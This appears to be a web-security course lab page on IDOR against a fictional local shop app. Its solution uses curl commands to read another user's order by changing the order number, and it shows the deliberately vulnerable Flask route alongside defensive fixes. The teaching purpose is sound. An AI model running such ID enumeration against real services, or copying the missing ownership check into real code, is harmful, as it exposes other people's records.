@@ -1,0 +1,110 @@
+---
+title: "Lab 1: IDOR"
+kind: lab
+difficulty: beginner
+minutes: 30
+sidebar:
+  order: 101
+---
+import LabMeta from '@components/LabMeta.astro';
+import LabScope from '@components/LabScope.astro';
+import Hint from '@components/Hint.astro';
+import Solution from '@components/Solution.astro';
+import Defensive from '@components/Defensive.astro';
+import CompleteButton from '@components/CompleteButton.astro';
+
+<LabMeta env="docker" compose="labs/04-web-attacks/acme-shop/docker-compose.yml" />
+<LabScope />
+
+## Setup
+
+Start Acme Lab Shop, the fictional e-commerce app built for this chapter:
+
+```bash
+cd labs/04-web-attacks/acme-shop
+docker compose up -d --build
+curl -I http://127.0.0.1:5001/
+```
+
+You should see `HTTP/1.1 200 OK`. Log in through the browser at `http://127.0.0.1:5001/login` as `alice` / `sunshine`, or use `curl` as shown below.
+
+## Objective
+
+As `alice`, a customer, read the contents of an order that belongs to a different account, without ever being authorized to see it.
+
+## Walkthrough
+
+1. Log in as alice and look at your own order: `/order/101`.
+2. Guess that order IDs are sequential. Try `/order/102` and `/order/103`.
+3. Note what each one shows, and whose it actually is.
+4. Try an order ID that does not exist at all, such as `/order/999`, and compare the response.
+5. While still logged in as alice, try `/admin`. What stops you there, and how is that different from what did (or didn't) stop you on `/order`?
+
+## Hints
+
+<Hint n={1}>Nothing in the URL or the request proves which account an order belongs to. The server has to check that itself.</Hint>
+<Hint n={2}>A 404 for a missing order and a 200 for someone else's order look very different. That difference is informative on its own.</Hint>
+<Hint n={3}>Compare `/admin`'s status code with `/order/103`'s. One route checks a role; the other checks nothing at all.</Hint>
+
+## Solution
+
+<Solution>
+
+```bash
+curl -s -c alice.jar -d 'username=alice&password=sunshine' http://127.0.0.1:5001/login -o /dev/null -w "login: %{http_code}\n"
+curl -s -b alice.jar http://127.0.0.1:5001/order/101
+curl -s -b alice.jar http://127.0.0.1:5001/order/103
+curl -s -b alice.jar -o /dev/null -w "%{http_code}\n" http://127.0.0.1:5001/order/999
+curl -s -b alice.jar -o /dev/null -w "%{http_code}\n" http://127.0.0.1:5001/admin
+```
+
+Order 101 (alice's own):
+
+```text
+Order #101
+User id: 1
+Product id: 1
+Note: Ship to Alice's fictional address, 12 Lab Street
+```
+
+Order 103, requested by alice, but actually admin's:
+
+```text
+Order #103
+User id: 3
+Product id: 3
+Note: Internal test order - admin
+```
+
+Nothing about the request changed except the number in the URL, yet alice was shown a record that belongs to `user_id` 3, not her own `user_id` 1. A nonexistent order (`/order/999`) correctly returns `404`, so the route does check *whether a row exists*, it just never checks *who it belongs to*. By contrast, `/admin` returns `403` for alice, because that route does check her role, however imperfectly (Lab 7 revisits exactly how imperfectly). The order route has no equivalent check at all.
+
+Looking at `app.py` confirms it:
+
+```python
+@app.route("/order/<int:oid>")
+def order(oid):
+    user = current_user()
+    if not user:
+        return redirect(url_for("login"))
+    row = db().execute("SELECT * FROM orders WHERE id=?", (oid,)).fetchone()
+    if not row:
+        return "Not found", 404
+    return render_template("order.html", o=row, user=user)
+```
+
+The function confirms *a* user is logged in, but never compares `row["user_id"]` with `user["uid"]`. Any authenticated account can read any order simply by guessing its number.
+
+</Solution>
+
+## Defensive takeaways
+
+<Defensive>
+
+- Check ownership on every record-level route: `WHERE id=? AND user_id=?`, not just `WHERE id=?`.
+- Prefer non-sequential, non-guessable identifiers (such as UUIDs) for anything sensitive, as a second layer of defense, never as the only one.
+- Write an authorization test for every new endpoint that takes an ID: "can user A read user B's record?" should be a test case that fails loudly if it ever starts passing.
+- A `404` for a missing record and a `403` for one that exists but is not yours both leak less than a `200` with someone else's data. Decide deliberately which your application should return.
+
+</Defensive>
+
+<CompleteButton label="Mark lab complete" />
